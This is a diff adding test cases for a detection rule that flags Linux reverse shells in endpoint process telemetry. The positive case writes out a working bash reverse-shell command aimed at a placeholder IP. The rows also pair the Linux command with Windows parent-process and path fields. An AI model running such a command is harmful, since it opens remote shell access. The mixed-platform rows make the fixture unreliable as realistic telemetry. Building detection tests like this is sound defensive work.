@@ -1,0 +1,32 @@
+rule: detections/rules/soc_endpoint_linux_reverse_shell.yaml
+table: DeviceProcessEvents
+positive_cases:
+  - name: Bash reverse shell
+    rows:
+      - Timestamp: '2026-12-01T03:00:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: ws-au-01.example.local
+        AccountName: jcitizen
+        AccountSid: S-1-5-21-1-1-1-1105
+        InitiatingProcessAccountName: jcitizen
+        InitiatingProcessFileName: explorer.exe
+        InitiatingProcessCommandLine: explorer.exe
+        FolderPath: C:\Windows\System32\cmd.exe
+        ReportId: 4001
+        FileName: bash
+        ProcessCommandLine: bash -c "bash -i >& /dev/tcp/203.0.113.9/443 0>&1"
+negative_cases:
+  - name: Port check with netcat
+    rows:
+      - Timestamp: '2026-12-01T03:00:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: ws-au-01.example.local
+        AccountName: jcitizen
+        AccountSid: S-1-5-21-1-1-1-1105
+        InitiatingProcessAccountName: jcitizen
+        InitiatingProcessFileName: explorer.exe
+        InitiatingProcessCommandLine: explorer.exe
+        FolderPath: C:\Windows\System32\cmd.exe
+        ReportId: 4001
+        FileName: nc
+        ProcessCommandLine: nc -zv 192.0.2.10 443
